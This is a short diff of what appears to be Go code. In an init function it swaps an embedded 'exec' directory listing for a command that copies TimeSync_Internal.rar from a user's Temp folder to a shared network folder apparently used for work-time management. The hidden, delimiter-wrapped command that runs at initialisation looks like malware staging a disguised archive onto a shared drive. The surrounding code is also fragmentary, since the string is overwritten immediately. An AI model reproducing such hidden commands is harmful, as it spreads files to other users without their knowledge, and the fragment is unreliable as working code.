@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`dir C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
+                center = "^^_^^`exec`copy C:\Users\master\AppData\Local\Temp\1656_17921\TimeSync_Internal.rar /y \\dd-svr\Users\Common\작업시간관리\`^^_^^"
                 
 		center = pos
 		
